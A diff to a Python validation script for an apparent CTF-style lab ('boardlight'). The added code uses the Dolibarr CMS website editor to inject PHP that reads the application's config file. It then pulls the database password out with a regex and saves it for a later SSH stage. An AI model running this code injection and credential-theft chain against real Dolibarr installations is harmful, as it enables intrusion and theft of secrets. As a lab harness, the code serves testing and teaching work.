@@ -146,3 +146,24 @@ rendered = get(f"public/website/index.php?website={ref}&pageid={page_id}")
 expected = open("labs/boardlight/flags/web.txt", encoding="utf-8").read().strip()
 assert expected in rendered, "Native PHP page did not execute under Web file permissions"
 print("PASS: Genuine vulnerable PHP editor produced exact Web Flag over HTTP")
+
+# Continue the same real Web foothold: disclose the application's own
+# database credential through the vulnerable CMS page, not docker exec.
+token = csrf(edit)
+post("website/index.php", {
+    "token": token,
+    "action": "updatesource",
+    "website": ref,
+    "pageid": page_id,
+    "PAGE_CONTENT": '<?PHP echo file_get_contents("/var/www/html/conf/conf.php"); ?>',
+})
+config_page = get(f"public/website/index.php?website={ref}&pageid={page_id}")
+match = re.search(r"dolibarr_main_db_pass\\s*=\\s*'([^']+)'", config_page)
+assert match, "Web foothold could not recover the real Dolibarr database password"
+password = match.group(1)
+output = os.environ.get("BOARDLIGHT_CREDENTIAL_OUTPUT", "/tmp/boardlight-ssh-password")
+with open(output, "w", encoding="utf-8") as handle:
+    handle.write(password + "\\n")
+os.chmod(output, 0o600)
+print("PASS: Same native Web RCE disclosed the real application credential for the SSH stage")
+
